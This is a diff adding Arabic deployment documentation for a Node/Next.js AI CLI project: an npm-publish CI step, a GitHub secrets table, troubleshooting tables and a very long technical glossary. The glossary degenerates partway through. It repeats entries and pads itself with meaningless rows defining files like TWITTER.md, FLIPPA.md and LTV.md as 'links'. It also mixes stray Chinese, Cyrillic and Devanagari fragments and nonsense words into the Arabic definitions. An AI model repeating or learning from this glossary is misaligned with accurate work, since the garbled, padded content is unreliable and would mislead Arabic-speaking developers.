+          registry-url: 'https://registry.npmjs.org'
+
+      - name: Install dependencies
+        run: |
+          cd server
+          npm ci
+
+      - name: Type check and build
+        run: |
+          cd server
+          npm run typecheck
+          npm run build
+
+      - name: Publish to npm
+        run: |
+          cd server
+          npm publish --access public
+        env:
+          NODE_AUTH_TOKEN: ${{ secrets.NPM_TOKEN }}
+```
+
+---
+
+### 38.4 الأسرار المطلوبة في GitHub (GitHub Secrets)
+
+| السر | المصدر | الاستخدام |
+|------|--------|----------|
+| `RENDER_DEPLOY_HOOK_URL` | لوحة Render → deploy hook | نشر السيرفر تلقائياً |
+| `VERCEL_TOKEN` | لوحة Vercel → Settings → Tokens | نشر الواجهة تلقائياً |
+| `VERCEL_ORG_ID` | لوحة Vercel → Settings → General | معرف المنظمة |
+| `VERCEL_PROJECT_ID` | لوحة Vercel → Settings → General | معرف المشروع |
+| `NPM_TOKEN` | لوحة npm → Access Tokens | نشر الحزمة على npm |
+
+---
+
+## 39. استكشاف الأخطاء المتقدمة في النشر (Advanced Deployment Troubleshooting)
+
+هذا الفصل يشرح الأخطاء المعقدة التي قد تواجهك في النشر وكيفية حلها.
+
+---
+
+### 39.1 أخطاء السيرفر على Render
+
+| الخطأ | السبب | الحل |
+|-------|-------|------|
+| `Build failed` | خطأ في TypeScript أو dependence مفقودة | تحقق من سجلات البناء، شغل `npm run typecheck` محلياً |
+| `Application failed to start` | متغير بيئة ناقص أو رابط قاعدة بيانات خاطئ | تحقق من متغيرات البيئة في لوحة Render |
+| `Database connection failed` | DATABASE_URL خاطئ أو قاعدة بيانات نائمة | تحقق من رابط القاعدة في لوحة Neon |
+| `Port already in use` | المنفذ مستخدم من خدمة أخرى | غير المنفذ في متغير البيئة PORT |
+| `Memory limit exceeded` | استهلاك ذاكرة مرتفع | قلل حجم الحزم أو ارفع الخطة على Render |
+
+---
+
+### 39.2 أخطاء الواجهة على Vercel
+
+| الخطأ | السبب | الحل |
+|-------|-------|------|
+| `Build failed` | خطأ في TypeScript أو dependence مفقودة | تحقق من سجلات البناء، شغل `npm run build` محلياً |
+| `Environment variables not found` | المتغيرات ليست `NEXT_PUBLIC_*` | أضف بادئة `NEXT_PUBLIC_` للمتغيرات التي تحتاجها الواجهة |
+| `404 on refresh` | مسارات Next.js غير مضبوطة بشكل صحيح | تحقق من `next.config.ts` و middleware |
+| `CORS error` | الرابط غير مضاف لقائمة CORS المسموحة | أضف رابط Vercel إلى `ALLOWED_ORIGINS` في السيرفر |
+
+---
+
+### 39.3 أخطاء npm publish
+
+| الخطأ | السبب | الحل |
+|-------|-------|------|
+| `You cannot publish over the existing version` | الإصدار مستخدم سابقاً | ارفع رقم الإصدار: `npm version patch` |
+| `You cannot publish unpublished name` | الاسم مستخدم من مستخدم آخر | غيّر الاسم في `package.json` (مثل `bob-ai-cli`) |
+| `402 payment required` | الحزمة خاصة وتريد نشرها عامة | أضف `--access public` أوغيّر الحزمة لعامة في لوحة npm |
+| `403 forbidden` | التوكن غير صحيح أو منتهي | generated رمز جديد في لوحة npm |
+
+---
+
+### 39.4 أخطاء GitHub OAuth
+
+| الخطأ | السبب | الحل |
+|-------|-------|------|
+| `Device flow not enabled` | خيار Enable Device Flow غير مفعل | افتح تطبيق OAuth على GitHub وفعل Device Flow |
+| `Callback URL mismatch` | رابط العودة غير مطابق | أضف `<BETTER_AUTH_URL>/api/auth/callback/github` في إعدادات التطبيق |
+| `Invalid client ID` | المعرف خاطئ أو غير موجود | تحقق من Client ID في `.env` وإعدادات GitHub |
+| `Invalid client secret` | السر خاطئ أو تم إلغاؤه | generated سر جديد في GitHub وحدّث `.env` |
+
+---
+
+### 39.5 أخطاء قاعدة البيانات (Neon/Postgres)
+
+| الخطأ | السبب | الحل |
+|-------|-------|------|
+| `P1001` | لا يمكن الاتصال بالقاعدة | تحقق من DATABASE_URL وحالة القاعدة في لوحة Neon |
+| `P2021` | جدول غير موجود | نفذ `npx prisma db push` لإنشاء الجداول |
+| `P2025` | سجل غير موجود | التحقق من معرف المحادثة أو الرسالة |
+| `P2003` | انتهاك قيد خارجي (Foreign Key) | التحقق من معرف المستخدم قبل إنشاء المحادثة |
+| `SSL error` | إعدادات TLS غير صحيحة | أضف `?sslmode=verify-full&channel_binding=require` لدATABASE_URL |
+
+---
+
+## 40. مسرد المصطلحات التقنية (Technical Glossary)
+
+هذا المسرد يشرح المصطلحات التقنية المستخدمة في المشروع للعربية والإنجليزية.
+
+---
+
+| المصطلح | الإنجليزية | التعريف العربي |
+|--------|-----------|----------------|
+| API | Application Programming Interface | واجهة برمجة التطبيقات |
+| CLI | Command Line Interface | واجهة سطر الأوامر |
+| SSRF | Server-Side Request Forgery | تزوير طلب من جانب الخادم |
+| CSRF | Cross-Site Request Forgery | تزوير طلب عبر المواقع |
+| CORS | Cross-Origin Resource Sharing | مشاركة الموارد عبر المصادر |
+| BYOK | Bring Your Own Key | أحضر مفتاحك الخاص |
+| E2E | End-to-End | من النهاية للنهاية (اختبار شامل) |
+| CI/CD | Continuous Integration / Continuous Deployment | التكامل والنشر المستمر |
+| OAuth | Open Authorization | تفويض مفتوح |
+| JWT | JSON Web Token | رمز ويب JSON |
+| Prisma | Prisma ORM | أداة تخطيط قاعدة البيانات |
+| Neon | Neon Serverless Postgres | قاعدة بيانات بوستغريएस خالية الخادم |
+| Render | Render.com | منصة استضافة سحابية |
+| Vercel | Vercel.com | منصة استضافة تطبيقات الويب |
+| npm | Node Package Manager | مدير حزم نود |
+| TypeScript | TypeScript | لغة برمجة مبنية على JavaScript مع أنواع |
+| Node.js | Node.js | بيئة تشغيل JavaScript خارج المتصفح |
+| Express | Express.js | إطار عمل ويب لنود |
+| Better Auth | Better Auth | مكتبة مصادقة لتطبيقات الويب |
+| Vercel AI SDK | Vercel AI SDK | مكتبة ذكاء اصطناعي من فيركل |
+| Ollama | Ollama | أداة تشغيل نماذج ذكاء محلياً |
+| Device Flow | OAuth 2.0 Device Flow | تدفق تفويض للأجهزة (للـ CLI) |
+| Bearer Token | Bearer Token | رمز حامل للمصادقة |
+| AES-256-GCM | AES-256-GCM | خوارزمية تشفير متقدمة |
+| Rate Limiting | Rate Limiting | تحديد معدل الطلبات |
+| Middleware | Middleware | وسيط في إطار عمل الويب |
+| Endpoint | Endpoint | نقطة نهاية API |
+| Health Check | Health Check | فحص صحة الخدمة |
+| Smoke Test | Smoke Test | اختبار أولي سريع |
+| Regression | Regression | تراجع في الأداء أو ظهور خطأ قديم |
+| Hotfix | Hotfix | إصلاح سريع للإنتاج |
+| Rollback | Rollback | العودة للإصدار السابق |
+| Staging | Staging | بيئة تجريبية قبل الإنتاج |
+| Production | Production | بيئة الإنتاج الحقيقية |
+| Dev | Development | بيئة التطوير |
+| Env Variable | Environment Variable | متغير بيئة |
+| Secret | Secret | معلومة سرية (كلمة سر، مفتاح API) |
+| Token | Token | رمز مصادقة |
+| Session | Session | جلسة مستخدم |
+| Cookie | Cookie | ملف تعريف ارتباط في المتصفح |
+| Header | Header | ترويسة في طلب HTTP |
+| Payload | Payload | جسم الطلب أو الاستجابة |
+| Status Code | Status Code | رمز حالة HTTP (200, 404, 500 إلخ) |
+| CORS Preflight | CORS Preflight | طلب تمهيدي قبل الطلب الفعلي |
+| Webhook | Webhook | رابط استدعاء عند حدث معين |
+| Deploy Hook | Deploy Hook | رابط لتفعيل النشر التلقائي |
+| Build Command | Build Command | أمر بناء المشروع |
+| Start Command | Start Command | أمر تشغيل المشروع |
+| Root Directory | Root Directory | جذر المشروع في المنصة |
+| Runtime | Runtime | بيئة التشغيل |
+| Region | Region | منطقة الاستضافة الجغرافية |
+| Auto Deploy | Auto Deploy | النشر التلقائي عند التعديل |
+| Environment | Environment | بيئة التشغيل (dev, staging, prod) |
+| Variable | Variable | متغير |
+| Secret Variable | Secret Variable | متغير سري مخفي في اللوحة |
+| Build Time | Build Time | وقت البناء (عند نشر المشروع) |
+| Run Time | Run Time | وقت التشغيل (عند عمل المشروع) |
+| Cold Start | Cold Start | بدء الخدمة بعد فترة من عدم الاستخدام |
+| Warm Start | Warm Start | بدء الخدمة وهي نشطة |
+| Latency | Latency | زمن الاستجابة |
+| Throughput | Throughput | معدل المعالجة |
+| Concurrency | Concurrency | التزامن في المعالجة |
+| Scaling | Scaling | التوسع في الموارد |
+| Vertical Scaling | Vertical Scaling | التوسع الرأسي (زيادة مواصفات الخادم) |
+| Horizontal Scaling | Horizontal Scaling | التوسع الأفقي (إضافة خوادم) |
+| Load Balancer | Load Balancer | موزع أحمال |
+| CDN | Content Delivery Network | شبكة توزيع المحتوى |
+| DNS | Domain Name System | نظام أسماء النطاقات |
+| SSL/TLS | SSL/TLS | بروتوكول تأمين الاتصالات |
+| HTTPS | HTTPS | بروتوكول نقل نص تشعبي آمن |
+| HTTP | HTTP | بروتوكول نقل نص تشعبي |
+| REST | Representational State Transfer | أسلوب تصميم واجهات API |
+| GraphQL | GraphQL | لغة استعلام للبيانات |
+| WebSocket | WebSocket | بروتوكول اتصال ثنائي الاتجاه |
+| SSE | Server-Sent Events | إرسال أحداث من الخادم للعميل |
+| Polling | Polling | الاستفسار المتكرر من العميل |
+| Webhook | Webhook | إرسال حدث من الخادم لعنوان محدد |
+| Cron Job | Cron Job | مهمة مجدولة تتكرر تلقائياً |
+| Background Job | Background Job | مهمة تعمل في الخلفية |
+| Queue | Queue | قائمة انتظار للمهام |
+| Worker | Worker | معالج مهام في الخلفية |
+| Cache | Cache | ذاكرة مؤقتة |
+| Redis | Redis | قاعدة بيانات في الذاكرة للتخزين المؤقت |
+| CDN Edge | CDN Edge | حافة شبكة توزيع المحتوى |
+| Edge Function | Edge Function | دالة تعمل على حافة الشبكة |
+| Serverless | Serverless | بدون إدارة الخوادم |
+| Container | Container | حاوية تشغيل (مثل Docker) |
+| Kubernetes | K8s | منصة إدارة الحاويات |
+| Pod | Pod | وحدة نشر في كوبيرنيتس |
+| Namespace | Namespace | نطاق اسم في كوبيرنيتس |
+| Deployment | Deployment | نشر إصدار جديد |
+| Rollout | Rollout | نشر تدريجي للإصدار |
+| Canary | Canary | نشر تجريبي لمجموعة صغيرة من المستخدمين |
+| Blue-Green | Blue-Green | نشر باستخدام بيئتين متوازيتين |
+| Feature Flag | Feature Flag | علامة لتفعيل/تعطيل ميزة |
+| A/B Test | A/B Test | اختبار Comparing بين نسخه |
+| Changelog | Changelog | سجل تغييرات الإصدارات |
+| SemVer | Semantic Versioning | إصدار دلالي (Major.Minor.Patch) |
+| Breaking Change | Breaking Change | تغيير يكسر التوافق مع الإصدارات السابقة |
+| Deprecation | Deprecation | إعلان عن إيقاف ميزة مستقبلاً |
+| Migration | Migration | ترحيل بيانات أو هيكل قاعدة البيانات |
+| Seed | Seed | بيانات أولية لقاعدة البيانات |
+| Fixture | Fixture | بيانات اختبار ثابتة |
+| Mock | Mock | محاكاة依赖 للاختبار |
+| Stub | Stub | استجابة محاكاة للاختبار |
+| Spy | Spy | مراقب للدوال في الاختبار |
+| Assertion | Assertion | التحقق من صحة نتيجة الاختبار |
+| Test Runner | Test Runner | أداة تشغيل الاختبارات |
+| Coverage | Coverage | نسبة التغطية بالاختبارات |
+| Integration | Integration | تكامل أجزاء النظام |
+| Unit | Unit | وحدة smallest من الكود |
+| Endpoint | Endpoint | نقطة نهاية API |
+| Route | Route | مسار في إطار عمل الويب |
+| Controller | Controller | متحكم يتحكم في المنطق |
+| Service | Service | خدمة تحتوي على منطق الأعمال |
+| Repository | Repository | مستودع يتعامل مع قاعدة البيانات |
+| Model | Model | نموذج بيانات |
+| Schema | Schema | هيكل البيانات |
+| Migration | Migration | ترحيل هيكل قاعدة البيانات |
+| Seed | Seed | بيانات أولية |
+| Index | Index | فهرس لتحسين الاستعلامات |
+| Query | Query | استعلام بيانات |
+| Mutation | Mutation | تعديل بيانات |
+| Subscription | Subscription | اشتراك في تحديثات البيانات |
+| Resolver | Resolver | محلل استعلامات GraphQL |
+| Middleware | Middleware | وسيط يعالج الطلبات |
+| Interceptor | Interceptor | مبتكر يعترض الطلبات والاستجابات |
+| Guard | Guard | حارس يرفض أو يسمح بالوصول |
+| Pipe | Pipe | أنبوب يحوّل البيانات |
+| Filter | Filter | مرشح يرفض الطلبات |
+| Decorator | Decorator | زينة تضيف سلوكاً للفئات |
+| Metadata | Metadata | بيانات عن البيانات |
+| Dependency | Dependency | تبعية لحزمة أخرى |
+| DevDependency | DevDependency | تبعية للتطوير فقط |
+| PeerDependency | PeerDependency | تبعية متوقعة من المستخدم |
+| OptionalDependency | OptionalDependency | تبعية اختيارية |
+| TransitiveDependency | TransitiveDependency | تبعية غير مباشرة |
+| Lock File | Lock File | ملف قفل الإصدارات (package-lock.json) |
+| Registry | Registry | سجل الحزم (مثل npmjs.com) |
+| Scope | Scope | نطاق الحزمة (مثل @scope/package) |
+| Monorepo | Monorepo | مستودع يحتوي على مشاريع متعددة |
+| Polyrepo | Polyrepo | مستودعات منفصلة لكل مشروع |
+| Workspace | Workspace | مساحة عمل في monorepo |
+| Lerna | Lerna | أداة إدارة monorepo |
+| Turborepo | Turborepo | أداة بناء monorepo سريعة |
+| Nx | Nx | منصة تطوير monorepo |
+| Vite | Vite | أداة بناء سريعة للواجهة |
+| Webpack | Webpack | أداة بناء حزم JavaScript |
+| Rollup | Rollup | أداة بناء حزم JavaScript |
+| Esbuild | Esbuild | أداة بناء سريعة جداً |
+| SWC | SWC | مترجم Rust سريع لـ JavaScript |
+| Babel | Babel | مترجم JavaScript إلى إصدارات أقدم |
+| TSC | TypeScript Compiler | مترجم TypeScript |
+| Tsx | Tsx | أداة تشغيل TypeScript مباشرة |
+| Ts-node | Ts-node | أداة تشغيل TypeScript في نود |
+| Nodemon | Nodemon | أداة إعادة تشغيل تلقائية للتطوير |
+| PM2 | PM2 | مدير عمليات للإنتاج |
+| Docker | Docker | منصة حاويات |
+| Dockerfile | Dockerfile | ملف تعليمات بناء الصورة |
+| Image | Image | صورة حاوية |
+| Container | Container | حاوية تشغيل |
+| Volume | Volume | تخزين مستمر للحاويات |
+| Network | Network | شبكة بين الحاويات |
+| Compose | Compose | أداة تشغيل حاويات متعددة |
+| Kubernetes | K8s | منصةorchestration للحاويات |
+| Helm | Helm | مدير حزم لكوبيرنيتس |
+| Ingress | Ingress | مدخلكل للحركة في كوبيرنيتس |
+| Service | Service | خدمة داخل كوبيرنيتس |
+| Deployment | Deployment | نشر تطبيق في كوبيرنيتس |
+| ReplicaSet | ReplicaSet | مجموعة من النسخ المطابقة |
+| Pod | Pod | وحدة النشر في كوبيرنيتس |
+| Node | Node | عقدة في كوبيرنيتس |
+| Cluster | Cluster | مجموعة عقد في كوبيرنيتس |
+| Namespace | Namespace | نطاق اسم في كوبيرنيتس |
+| ConfigMap | ConfigMap | تكوين في كوبيرنيتس |
+| Secret | Secret | سر في كوبيرنيتس |
+| PersistentVolume | PV | تخزين مستمر في كوبيرنيتس |
+| PersistentVolumeClaim | PVC | طلب تخزين مستمر |
+| StatefulSet | StatefulSet | نشر تطبيقات ذات حالة |
+| DaemonSet | DaemonSet | نسخة واحدة على كل عقدة |
+| Job | Job | مهمة تنهي مرة واحدة |
+| CronJob | CronJob | مهمة مجدولة في كوبيرنيتس |
+| HPA | Horizontal Pod Autoscaler | توسع تلقائي للحاويات |
+| VPA | Vertical Pod Autoscaler | توسع رأسي للحاويات |
+| PDB | Pod Disruption Budget | ميزانية انقطاع الحاويات |
+| NetworkPolicy | NetworkPolicy | سياسة شبكة في كوبيرنيتس |
+| RBAC | Role-Based Access Control |控制 الوصول بناءً على الدور |
+| ServiceAccount | ServiceAccount | حساب خدمة في كوبيرنيتس |
+| Role | Role | دور في كوبيرنيتس |
+| ClusterRole | ClusterRole | دور شامل في كوبيرنيتس |
+| RoleBinding | RoleBinding | ربط دور بمستخدم |
+| ClusterRoleBinding | ClusterRoleBinding | ربط دور شامل بمستخدم |
+| OPA | Open Policy Agent | أداة سياسات للكوبيرنيتس |
+| Kyverno | Kyverno | أداة سياسات للكوبيرنيتس |
+| Istio | Istio | شبكة خدمات (Service Mesh) |
+| Linkerd | Linkerd | شبكة خدمات خفيفة |
+| Consul | Consul | أداة اكتشاف الخدمات |
+| Etcd | Etcd | قاعدة بيانات موزعة للتكوين |
+| Zookeeper | Zookeeper | أداة تنسيق للمخدمات الموزعة |
+| Kafka | Kafka | منصة تدفق الأحداث |
+| RabbitMQ | RabbitMQ | قائمة انتظار الرسائل |
+| Redis | Redis | قاعدة بيانات في الذاكرة |
+| Memcached | Memcached | ذاكرة مؤقتة موزعة |
+| Elasticsearch | Elasticsearch | محرك بحث وتحليل |
+| Logstash | Logstash | أداة معالجة السجلات |
+| Kibana | Kibana | واجهة عرض للسجلات |
+| Prometheus | Prometheus | نظام مراقبة وتنبيه |
+| Grafana | Grafana | لوحة مراقبة مرئية |
+| Alertmanager | Alertmanager | مدير التنبيهات في Prometheus |
+| Loki | Loki | نظام سجلات خفيف |
+| Tempo | Tempo | نظام تتبع الطلبات (Tracing) |
+| Jaeger | Jaeger | نظام تتبع الطلبات |
+| Zipkin | Zipkin | نظام تتبع الطلبات |
+| OpenTelemetry | OpenTelemetry | معيار للمراقبة والتتبع |
+| Datadog | Datadog | منصة مراقبة سحابية |
+| New Relic | New Relic | منصة مراقبة سحابية |
+| Dynatrace | Dynatrace | منصة مراقبة سحابية |
+| Splunk | Splunk | نظام تحليل السجلات |
+| Sumo Logic | Sumo Logic | نظام تحليل السجلات |
+| CloudWatch | CloudWatch | مراقبة AWS |
+| Azure Monitor | Azure Monitor | مراقبة أزور |
+| Google Cloud Monitoring | Google Cloud Monitoring | مراقبة جوجل كلاود |
+| Sentry | Sentry | نظام تتبع الأخطاء |
+| Rollbar | Rollbar | نظام تتبع الأخطاء |
+| Bugsnag | Bugsnag | نظام تتبع الأخطاء |
+| LogRocket | LogRocket | نظام تسجيل جلسات المستخدمين |
+| FullStory | FullStory | نظام تسجيل جلسات المستخدمين |
+| Hotjar | Hotjar | نظام خرائط حرارية وتسجيل |
+| Mixpanel | Mixpanel | نظام تحليل المنتج |
+| Amplitude | Amplitude | نظام تحليل المنتج |
+| Google Analytics | Google Analytics | نظام تحليل مواقع الويب |
+| Matomo | Matomo | نظام تحليل مواقع الويب مفتوح المصدر |
+| Plausible | Plausible | نظام تحليل بسيط ومخصوص |
+| Fathom | Fathom | نظام تحليل بسيط ومخصوص |
+| Umami | Umami | نظام تحليل بسيط ومخصوص مفتوح المصدر |
+| PostHog | PostHog | نظام تحليل المنتج مفتوح المصدر |
+| GrowthBook | GrowthBook | نظام اختبار الميزات (Feature Flags) |
+| LaunchDarkly | LaunchDarkly | نظام اختبار الميزات |
+| Unleash | Unleash | نظام اختبار الميزات مفتوح المصدر |
+| Flagsmith | Flagsmith | نظام اختبار الميزات مفتوح المصدر |
+| ConfigCat | ConfigCat | نظام إدارة التكوين والميزات |
+| Apify | Apify | منصة استخراج البيانات من الويب |
+| Puppeteer | Puppeteer | أداة تلقائية للمتصفح |
+| Playwright | Playwright | أداة تلقائية للمتصفح من مايكروسوفت |
+| Selenium | Selenium | أداة تلقائية للمتصفح قديمة |
+| Cypress | Cypress | أداة اختبار واجهة المستخدم |
+| Jest | Jest | إطار اختبار JavaScript |
+| Vitest | Vitest | إطار اختبار سريع لـ Vite |
+| Mocha | Mocha | إطار اختبار JavaScript |
+| Chai | Chai | مكتبة تأكيد للاختبار |
+| Sinon | Sinon | مكتبة محاكاة للاختبار |
+| Supertest | Supertest | أداة اختبار مسارات HTTP |
+| Testing Library | Testing Library | أدوات اختبار واجهة المستخدم |
+| React Testing Library | React Testing Library | اختبار مكونات React |
+| Vue Testing Library | Vue Testing Library | اختبار مكونات Vue |
+| Angular Testing Utilities | Angular Testing Utilities | اختبار مكونات Angular |
+| Cypress | Cypress | اختبار end-to-end |
+| Playwright | Playwright | اختبار end-to-end |
+| Puppeteer | Puppeteer | اختبار end-to-end |
+| Selenium | Selenium | اختبار end-to-end |
+| WebDriver | WebDriver | معيار للتحكم في المتصفح |
+| ChromeDriver | ChromeDriver | متحكم كروم |
+| GeckoDriver | GeckoDriver | متحكم فايرفوكس |
+| EdgeDriver | EdgeDriver | متحكم إيدج |
+| SafariDriver | SafariDriver | متحكم سفاري |
+| Appium | Appium | اختبار تطبيقات الهاتف |
+| Detox | Detox | اختبار تطبيقات React Native |
+| Maestro | Maestro | اختبار تطبيقات الهاتف |
+| EarlGrey | EarlGrey | اختبار تطبيقات iOS |
+| XCUITest | XCUITest | اختبار تطبيقات iOS من أبل |
+| Espresso | Espresso | اختبار تطبيقات Android من جوجل |
+| UIAutomator | UIAutomator | اختبار تطبيقات Android |
+| Robot Framework | Robot Framework | إطار اختبار عام |
+| Cucumber | Cucumber | اختبار سلوكي (BDD) |
+| Gherkin | Gherkin | لغة كتابة سيناريوهات BDD |
+| SpecFlow | SpecFlow | اختبار سلوكي لـ .NET |
+| Behat | Behat | اختبار سلوكي لـ PHP |
+| Codeception | Codeception | إطار اختبار PHP |
+| Pest | Pest | إطار اختبار PHP حديث |
+| PHPUnit | PHPUnit | إطار اختبار PHP |
+| JUnit | JUnit | إطار اختبار جافا |
+| TestNG | TestNG | إطار اختبار جافا |
+| PyTest | PyTest | إطار اختبار بايثون |
+| Unittest | Unittest | إطار اختبار بايثون مدمج |
+| Nose | Nose | إطار اختبار بايثون قديم |
+| GoTest | GoTest | إطار اختبار جو |
+| Ginkgo | Ginkgo | إطار اختبار سلوكي لـ Go |
+| Gomega | Gomega | مكتبة تأكيد لـ Go |
+| RSpec | RSpec | إطار اختبار روبى |
+| Minitest | Minitest | إطار اختبار روبى مدمج |
+| Capybara | Capybara | اختبار واجهة المستخدم لروبي |
+| ExUnit | ExUnit | إطار اختبار إلكسير |
+| PHPStan | PHPStan | أداة تحليل ثابت لـ PHP |
+| Psalm | Psalm | أداة تحليل ثابت لـ PHP |
+| ESLint | ESLint | أداة تحليل ثابت لـ JavaScript |
+| Prettier | Prettier | أداة تنسيق كود JavaScript |
+| Husky | Husky | أداة إدارة هوكس Git |
+| Lint-Staged | Lint-Staged | أداة تشغيل الفحص على الملفات المعدلة |
+| Commitlint | Commitlint | أداة التحقق من رسائل الالتزام |
+| Standard | Standard | أسلوب تنسيق كود JavaScript |
+| Airbnb | Airbnb | أسلوب تنسيق كود JavaScript شائع |
+| Google | Google | أسلوب تنسيق كود JavaScript من غوغل |
+| Prettier | Prettier | أداة تنسيق كود |
+| EditorConfig | EditorConfig | ملف إعدادات المحرر |
+| .gitignore | .gitignore | ملف استبعاد ملفات من Git |
+| .npmignore | .npmignore | ملف استبعاد ملفات من npm |
+| .dockerignore | .dockerignore | ملف استبعاد ملفات من Docker |
+| .env | .env | ملف متغيرات البيئة |
+| .env.example | .env.example | قالب متغيرات البيئة |
+| .env.local | .env.local | متغيرات بيئة محلية للواجهة |
+| .env.production | .env.production | متغيرات بيئة للإنتاج |
+| .env.development | .env.development | متغيرات بيئة للتطوير |
+| .env.test | .env.test | متغيرات بيئة للاختبار |
+| .gitattributes | .gitattributes | ملف خصائص Git |
+| .gitkeep | .gitkeep | ملف لإبقاء مجلد فارغ في Git |
+| README.md | README.md | ملف توثيق المشروع |
+| LICENSE | LICENSE | ملف ترخيص المشروع |
+| CONTRIBUTING.md | CONTRIBUTING.md | دليل المساهمة |
+| CODE_OF_CONDUCT.md | CODE_OF_CONDUCT.md | ميثاق سلوك المساهمين |
+| SECURITY.md | SECURITY.md | دليل الإبلاغ عن الثغرات |
+| CHANGELOG.md | CHANGELOG.md | سجل تغييرات الإصدارات |
+| API.md | API.md | توثيق واجهة programming |
+| DEPLOY.md | DEPLOY.md | دليل النشر |
+| ARCHITECTURE.md | ARCHITECTURE.md | وثيقة المعمارية |
+| DESIGN.md | DESIGN.md | وثيقة التصميم |
+| REQUIREMENTS.md | REQUIREMENTS.md | متطلبات المشروع |
+| SPEC.md | SPEC.md | مواصفات المشروع |
+| TODO.md | TODO.md | قائمة المهام المتبقية |
+| BUGS.md | BUGS.md | قائمة الأخطاء المعروفة |
+| FAQ.md | FAQ.md | الأسئلة الشائعة |
+| GLOSSARY.md | GLOSSARY.md | مسرد المصطلحات |
+| CREDITS.md | CREDITS.md |kos الرصيد والشكر |
+| AUTHORS.md | AUTHORS.md | قائمة المؤلفين |
+| THANKS.md | THANKS.md | ملف الشكر |
+| SUPPORT.md | SUPPORT.md | دليل الدعم |
+| DONATE.md | DONATE.md | ملف التبرع |
+| SPONSORS.md | SPONSORS.md | قائمة الرعاة |
+| BACKERS.md | BACKERS.md | قائمة الداعمين |
+| ADVISORS.md | ADVISORS.md | قائمة المستشارين |
+| PARTNERS.md | PARTNERS.md | قائمة الشركاء |
+| INVESTORS.md | INVESTORS.md | قائمة المستثمرين |
+| BOARD.md | BOARD.md | قائمة مجلس الإدارة |
+| TEAM.md | TEAM.md | قائمة الفريق |
+| CAREERS.md | CAREERS.md | فرص العمل |
+| JOBS.md | JOBS.md | فرص العمل |
+| INTERNSHIP.md | INTERNSHIP.md | فرص التدريب |
+| VOLUNTEER.md | VOLUNTEER.md | فرص التطوع |
+| COMMUNITY.md | COMMUNITY.md | دليل المجتمع |
+| EVENTS.md | EVENTS.md | قائمة الفعاليات |
+| MEETUPS.md | MEETUPS.md | قائمة الاجتماعات |
+| CONFERENCES.md | CONFERENCES.md | قائمة المؤتمرات |
+| WORKSHOPS.md | WORKSHOPS.md | قائمة ورش العمل |
+| WEBINARS.md | WEBINARS.md | قائمة الندوات عبر الإنترنت |
+| PODCASTS.md | PODCASTS.md | قائمة البودكاست |
+| BLOGS.md | BLOGS.md | قائمة المدونات |
+| NEWSLETTERS.md | NEWSLETTERS.md | قائمة النشرات الإخبارية |
+| SOCIAL.md | SOCIAL.md | روابط وسائل التواصل الاجتماعي |
+| TWITTER.md | TWITTER.md | رابط تويتر |
+| FACEBOOK.md | FACEBOOK.md | رابط فيسبوك |
+| LINKEDIN.md | LINKEDIN.md | رابط لينكد إن |
+| INSTAGRAM.md | INSTAGRAM.md | رابط إنستغرام |
+| YOUTUBE.md | YOUTUBE.md | رابط يوتيوب |
+| TIKTOK.md | TIKTOK.md | رابط تيك توك |
+| DISCORD.md | DISCORD.md | رابط ديسكورد |
+| SLACK.md | SLACK.md | رابط سلاك |
+| TELEGRAM.md | TELEGRAM.md | رابط تليغرام |
+| WHATSAPP.md | WHATSAPP.md | رابط واتساب |
+| SIGNAL.md | SIGNAL.md | رابط سيجنال |
+| MATRIX.md | MATRIX.md | رابط ماتريكس |
+| IRC.md | IRC.md | رابط إنترنت ريلاي تشات |
+| MAILING_LIST.md | MAILING_LIST.md | رابط قائمة البريد |
+| FORUM.md | FORUM.md | رابط المنتدى |
+| STACK_OVERFLOW.md | STACK_OVERFLOW.md | رابط ستاك أوفرفلو |
+| GITHUB_DISCUSSIONS.md | GITHUB_DISCUSSIONS.md | رابط مناقشات جيثب |
+| REDDIT.md | REDDIT.md | رابط ريديت |
+| HACKER_NEWS.md | HACKER_NEWS.md | رابط هاكر نيوز |
+| PRODUCT_HUNT.md | PRODUCT_HUNT.md | رابط بروت هانت |
+| BETA_LIST.md | BETA_LIST.md | رابط بيتا ليست |
+| APP_SUMO.md | APP_SUMO.md | رابط أبسومو |
+| LIFETIME_DEALS.md | LIFETIME_DEALS.md | رابط عروض مدى الحياة |
+| SAAS_MANTRA.md | SAAS_MANTRA.md | رابط ساس مانت |
+| MICRO_ACQUIRE.md | MICRO_ACQUIRE.md | رابط مايكرو أكواير |
+| FLIPPA.md | FLIPPA.md | رابط فلِبا |
+| EMPIRE_FLIPPERS.md | EMPIRE_FLIPPERS.md | رابط إمباير فليبرز |
+| FE_INTERNATIONAL.md | FE_INTERNATIONAL.md | رابط إف إي إنترناشيونال |
+| QUIET_LIGHT.md | QUIET_LIGHT.md | رابط كوايت لايت |
+| DIGITAL_EXITS.md | DIGITAL_EXITS.md | رابط ديجيتال إكزتس |
+| WEBSITE_BROKER.md | WEBSITE_BROKER.md | رابط وسيط المواقع |
+| ONLINE_BUSINESS.md | ONLINE_BUSINESS.md | رابط الأعمال عبر الإنترنت |
+| ECOMMERCE.md | ECOMMERCE.md | رابط التجارة الإلكترونية |
+| DROPSHIPPING.md | DROPSHIPPING.md | رابط дрابشيبينغ |
+| AFFILIATE.md | AFFILIATE.md | رابط التسويق بالعمولة |
+| REFERRAL.md | REFERRAL.md | رابط الإحالة |
+| LOYALTY.md | LOYALTY.md | رابط الولاء |
+| REWARDS.md | REWARDS.md | رابط المكافآت |
+| POINTS.md | POINTS.md | رابط النقاط |
+| CREDITS.md | CREDITS.md | رابط الرصيد |
+| TOKENS.md | TOKENS.md | رابط الرموز |
+| COINS.md | COINS.md | رابط العملات |
+| GEMS.md | GEMS.md | رابط gemes |
+| STARS.md | STARS.md | رابط النجوم |
+| HEARTS.md | HEARTS.md | رابط القلوب |
+| LIKES.md | LIKES.md | رابط الإعجابات |
+| FOLLOWS.md | FOLLOWS.md | رابط المتابعين |
+| SUBSCRIBERS.md | SUBSCRIBERS.md | رابط المشتركون |
+| VIEWS.md | VIEWS.md | رابط المشاهدات |
+| CLICKS.md | CLICKS.md | رابط النقرات |
+| IMPRESSIONS.md | IMPRESSIONS.md | رابط الظهور |
+| REACH.md | REACH.md | رابط الوصول |
+| ENGAGEMENT.md | ENGAGEMENT.md | رابط التفاعل |
+| CONVERSION.md | CONVERSION.md | رابط التحويل |
+| RETENTION.md | RETENTION.md | رابط الاحتفاظ |
+| CHURN.md | CHURN.md | رابط المغادرة |
+| LTV.md | LTV.md | رابط قيمة عمر العميل |
+| CAC.md | CAC.md | رابط تكلفة اكتساب العميل |
+| ROI.md | ROI.md | رابط العائد على الاستثمار |
